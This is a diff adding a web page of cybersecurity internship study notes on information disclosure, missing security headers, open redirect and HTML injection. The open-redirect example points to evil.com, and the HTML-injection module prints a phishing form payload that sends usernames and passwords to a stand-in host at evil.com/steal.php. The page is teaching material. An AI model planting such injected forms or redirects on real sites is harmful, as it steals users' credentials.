@@ -1,0 +1,480 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cybersecurity Internship Notes</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&family=Fira+Code:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-main: #0a0a0a;
+            --bg-sidebar: #121212;
+            --bg-card: #1a1a1a;
+            --text-main: #e0e0e0;
+            --text-muted: #999999;
+            --accent-red: #ff3333;
+            --accent-red-hover: #ff4c4c;
+            --accent-dark-red: #800000;
+            --border-color: #333333;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            scroll-behavior: smooth;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: var(--bg-main);
+            color: var(--text-main);
+            display: flex;
+            min-height: 100vh;
+            line-height: 1.6;
+            overflow-x: hidden;
+        }
+
+        /* Sidebar Styling */
+        .sidebar {
+            width: 260px;
+            background-color: var(--bg-sidebar);
+            position: fixed;
+            height: 100vh;
+            border-right: 1px solid var(--border-color);
+            display: flex;
+            flex-direction: column;
+            padding: 2rem 0;
+            z-index: 10;
+        }
+
+        .sidebar-header {
+            padding: 0 2rem 2rem;
+            border-bottom: 1px solid var(--border-color);
+            margin-bottom: 1rem;
+        }
+
+        .sidebar-header h1 {
+            font-family: 'Fira Code', monospace;
+            font-size: 1.2rem;
+            color: var(--text-main);
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .sidebar-header h1 .accent {
+            color: var(--accent-red);
+        }
+
+        .nav-links {
+            list-style: none;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .nav-links li a {
+            display: block;
+            padding: 1rem 2rem;
+            color: var(--text-muted);
+            text-decoration: none;
+            font-weight: 600;
+            transition: all 0.3s ease;
+            position: relative;
+        }
+
+        .nav-links li a:hover,
+        .nav-links li a.active {
+            color: var(--text-main);
+            background-color: rgba(255, 51, 51, 0.1);
+        }
+
+        .nav-links li a.active::before {
+            content: '';
+            position: absolute;
+            left: 0;
+            top: 0;
+            height: 100%;
+            width: 4px;
+            background-color: var(--accent-red);
+        }
+
+        /* Main Content */
+        .main-content {
+            margin-left: 260px;
+            padding: 3rem 4rem;
+            width: calc(100% - 260px);
+            display: flex;
+            flex-direction: column;
+            gap: 4rem;
+        }
+
+        .section-header {
+            margin-bottom: 2rem;
+        }
+
+        h2.module-title {
+            font-family: 'Fira Code', monospace;
+            font-size: 2.2rem;
+            color: var(--accent-red);
+            margin-bottom: 0.5rem;
+            border-bottom: 2px solid var(--border-color);
+            padding-bottom: 1rem;
+            display: inline-block;
+        }
+
+        p.module-subtitle {
+            color: var(--text-muted);
+            font-size: 1.1rem;
+            margin-bottom: 2rem;
+        }
+
+        .card {
+            background-color: var(--bg-card);
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            padding: 2rem;
+            margin-bottom: 2rem;
+            transition: transform 0.3s ease, border-color 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .card:hover {
+            transform: translateY(-5px);
+            border-color: var(--accent-red);
+            box-shadow: 0 4px 20px rgba(255, 51, 51, 0.1);
+        }
+
+        .card h3 {
+            font-family: 'Fira Code', monospace;
+            font-size: 1.3rem;
+            margin-bottom: 1rem;
+            color: var(--text-main);
+        }
+
+        .card p {
+            color: var(--text-muted);
+            margin-bottom: 1rem;
+        }
+
+        .card ul {
+            list-style-position: outside;
+            color: var(--text-muted);
+            margin-left: 1.5rem;
+            margin-bottom: 1rem;
+        }
+
+        .card ul li {
+            margin-bottom: 0.5rem;
+        }
+
+        code {
+            font-family: 'Fira Code', monospace;
+            background-color: rgba(0, 0, 0, 0.5);
+            padding: 0.2rem 0.4rem;
+            border-radius: 4px;
+            color: #ff9999;
+            font-size: 0.9em;
+        }
+
+        /* Call to Action */
+        .cta-section {
+            background: linear-gradient(135deg, var(--bg-card) 0%, #2a0b0b 100%);
+            border: 1px solid var(--accent-dark-red);
+            border-radius: 12px;
+            padding: 3rem;
+            text-align: center;
+            margin-top: 2rem;
+            position: relative;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .cta-section::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            background: var(--accent-red);
+        }
+
+        .cta-section h2 {
+            font-family: 'Fira Code', monospace;
+            font-size: 2rem;
+            margin-bottom: 1rem;
+            color: #fff;
+        }
+
+        .cta-section p {
+            color: var(--text-muted);
+            margin-bottom: 2rem;
+            font-size: 1.1rem;
+            max-width: 600px;
+        }
+
+        .btn-primary {
+            display: inline-block;
+            background-color: var(--accent-red);
+            color: #fff;
+            text-decoration: none;
+            padding: 1rem 2.5rem;
+            border-radius: 4px;
+            font-weight: 600;
+            font-family: 'Fira Code', monospace;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            transition: all 0.3s ease;
+            border: none;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255, 51, 51, 0.2);
+        }
+
+        .btn-primary:hover {
+            background-color: var(--accent-red-hover);
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(255, 51, 51, 0.4);
+        }
+
+        /* Responsive Design */
+        @media (max-width: 900px) {
+            body {
+                flex-direction: column;
+            }
+
+            .sidebar {
+                width: 100%;
+                height: auto;
+                position: relative;
+                flex-direction: column;
+                padding: 1rem;
+                border-right: none;
+                border-bottom: 1px solid var(--border-color);
+            }
+
+            .sidebar-header {
+                padding: 0 0 1rem;
+                margin-bottom: 1rem;
+                text-align: center;
+            }
+
+            .nav-links {
+                flex-direction: row;
+                flex-wrap: wrap;
+                justify-content: center;
+                gap: 0.5rem;
+            }
+
+            .nav-links li a {
+                padding: 0.5rem 1rem;
+                border-radius: 4px;
+            }
+
+            .nav-links li a.active::before {
+                display: none;
+            }
+            .nav-links li a.active {
+                background-color: var(--accent-red);
+                color: #fff;
+            }
+
+            .main-content {
+                margin-left: 0;
+                width: 100%;
+                padding: 2rem 1.5rem;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Navigation Sidebar -->
+    <nav class="sidebar">
+        <div class="sidebar-header">
+            <h1>Notes<span class="accent">_</span>Sec</h1>
+        </div>
+        <ul class="nav-links">
+            <li><a href="#module-1" class="active">Module 1: Information Disclosure</a></li>
+            <li><a href="#module-2">Module 2: Security Headers Missing</a></li>
+            <li><a href="#module-3">Module 3: Open Redirect </a></li>
+            <li><a href="#module-4">Module 4: HTML Injection </a></li>
+            <li><a href="#practice-lab">Practice Lab</a></li>
+        </ul>
+    </nav>
+
+    <!-- Main Content Area -->
+    <main class="main-content">
+
+        <!-- Module 1 --> 
+        <section id="module-1">
+            <div class="section-header">
+                <h2 class="module-title">Module 1: Information Disclosure</h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 1</p>
+            </div>
+            
+            <div class="card">
+                <h3>How it works</h3>
+                <p>Information disclosure occurs when a website or web application unintentionally reveals sensitive 
+                    information to users or potential attackers. This data can include developer comments, source code snippets,
+                     database error details, or server version configurations that should otherwise be kept private..</p>
+                <ul>
+                     <h3>Attack Methods</h3>
+                    Error Messages: Attackers provide unexpected or malformed inputs 
+                    to force the server into throwing detailed database errors or stack traces that reveal code logic.</li>
+                    <li> Code Comments: Attackers inspect the HTML source code to look for developer notes, 
+                    inline documentation, or forgotten hardcoded keys/passwords</li>
+                    <li>Robots.txt Analysis: Attackers review the robots.txt file to instantly find hidden directory paths or admin login 
+                        pages that developers asked search engines not to index.</li>
+                  <h3>Hands-on/Commands</h3>
+                    <li> Source Code: Open the website  
+                        in a browser and press Ctrl + U to inspect the HTML comments.</li>
+                   <li> Robots File Checking: Append /robots.txt to the website domain (e.g., [https://example.com/robots.txt](https://example.com/robots.txt)).</li>
+                   <li>Curl Command for Server Banner: Run the following command in your terminal to see if the server leaks its name 
+                    and version in the response headers: curl -I [https://example.com](https://example.com).</li>
+                    
+                </ul>
+            </div>
+
+
+        </section>
+
+        <!-- Module 2 -->
+        <section id="module-2">
+            <div class="section-header">
+                <h2 class="module-title">Module 2: Security Headers Missing</h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 2</p>
+            </div>
+            
+            <div class="card">
+                <h3>How it works</h3>
+             
+                <ul>
+                    <li>HTTP security headers are directives sent by the web server to the user's browser, instructing it on how to behave securely while handling the site's content.
+                     When these headers are missing or misconfigured, the browser defaults to less secure settings, leaving users vulnerable to client-side attacks.</li>
+                     <h3>Attack Methods</h3>
+                    <li>If the X-Frame-Options or Content-Security-Policy (CSP) headers are missing,
+                 an attacker can embed the vulnerable site into an iframe on a malicious domain to execute clickjacking attacks.</li>
+                 <li>If the Strict-Transport-Security (HSTS) header is absent, an attacker can downgrade a user's connection from HTTPS to HTTP, 
+                    allowing them to steal data via man-in-the-middle sniffing.</li> 
+                     <h3>Hands-on/Commands</h3>
+                    <li>Checking Headers via Curl: Run a simple header request to verify which security controls 
+                        are implemented: curl -I [https://example.com](https://example.com).</li>
+                        <li>Key Security Headers to Audit:</li>
+                        <li>Content-Security-Policy</li>
+                        <li>X-Frame-Options</li>
+                        <li>X-Content-Type-Options</li>
+
+                </ul>
+            </div>
+        </section>
+
+        <!-- Module 3 -->
+        <section id="module-3">
+            <div class="section-header">
+                <h2 class="module-title">Module 3: Open Redirect </h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 3/p>
+            </div>
+            
+            <div  class="card"> 
+                <h3>How it works</h3>
+                        
+                <p>Web applications often redirect users to different pages after specific actions, such as logging in. An open redirect
+                 vulnerability occurs when the destination URL in the redirect parameter is controlled by user input and is not properly 
+                 validated or restricted to safe domains</p>
+                 <h3>Attack Methods</h3>
+                <ul>
+                    <li>The attacker modifies the redirect parameter (e.g., ?next= or ?redirect=) inside a legitimate-looking link to point to an external malicious site.</li>
+                    <li>The victim clicks the link, trusts the initial legitimate domain name, but is automatically redirected to a phishing site designed to steal credentials.</li>
+                    <h3>Hands-on/Commands</h3>
+                    <li>Vulnerable URL Example: [https://example.com/login.php?redirect=https://evil.com](https://example.com/login.php?redirect=https://evil.com)</li>
+                    <li>When a user clicks this and completes the login process, the application unsafely forwards them to evil.com.</li>
+                </ul>
+            </div>
+
+            
+        </section>
+        
+        <!-- Module 4 -->
+        <section id="module-4">
+            <div class="section-header">
+                <h2 class="module-title">Module 4:HTML Injection </h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 4/p>
+            </div>
+            
+            <div class="card">
+                <h3>How it works</h3>
+                <ul>
+                    <li>HTML injection occurs when an application accepts user input (such as via comment fields, contact forms, or search bars) and displays it 
+                        back on the webpage without sanitizing or encoding the special characters. This allows an attacker to inject custom HTML tags directly into
+                         the page layout.</li>
+                          <h3>Attack Methods</h3>
+
+                         <li>Attackers submit inputs containing HTML structural tags instead of plain text.</li>
+                         <li>They use this to deface the page, display unauthorized text, or overlay fake login forms directly 
+                            on the legitimate webpage to trick other users.</li>
+                <h3>Hands-on / Commands</h3>
+                <li>
+                    Simple Payload (Inputting into a comment box): <h1>You have been hacked!</h1>.
+                </li>
+                <li>Phishing Form Injection Payload:</li>
+                <li>HTML HTML
+<form action="http://evil.com/steal.php">
+  Username: <input type="text" name="user"><br>
+  Password: <input type="password" name="pass"><br>
+  <input type="submit" value="Login">
+</form>
+
+
+                </li>
+                </ul>
+            </div>
+        </section>
+
+        <!-- Call to Action -->
+        <section id="practice-lab" class="cta-section">
+            <h2>Ready to put skills into practice?</h2>
+            <p>Access the assigned penetration testing environment to test your knowledge against vulnerable scenarios. Ensure you are connected to the lab VPN before proceeding.</p>
+            <a href="#" class="btn-primary" onclick="alert('Redirecting to the Penetration Testing Lab environment...'); return false;">Launch Pentest Lab</a>
+        </section>
+
+    </main>
+
+    <!-- JavaScript for active nav link highlighting -->
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            const sections = document.querySelectorAll('section');
+            const navLinks = document.querySelectorAll('.nav-links li a');
+
+            const observerOptions = {
+                root: null,
+                rootMargin: '-20% 0px -70% 0px',
+                threshold: 0
+            };
+
+            const observer = new IntersectionObserver((entries) => {
+                entries.forEach(entry => {
+                    if (entry.isIntersecting) {
+                        // Remove active class from all
+                        navLinks.forEach(link => link.classList.remove('active'));
+                        
+                        // Add active class to corresponding link
+                        const activeId = entry.target.getAttribute('id');
+                        const activeLink = document.querySelector(`.nav-links li a[href="#${activeId}"]`);
+                        if(activeLink) {
+                            activeLink.classList.add('active');
+                        }
+                    }
+                });
+            }, observerOptions);
+
+            sections.forEach(section => {
+                observer.observe(section);
+            });
+        });
+    </script>
+</body>
+</html>
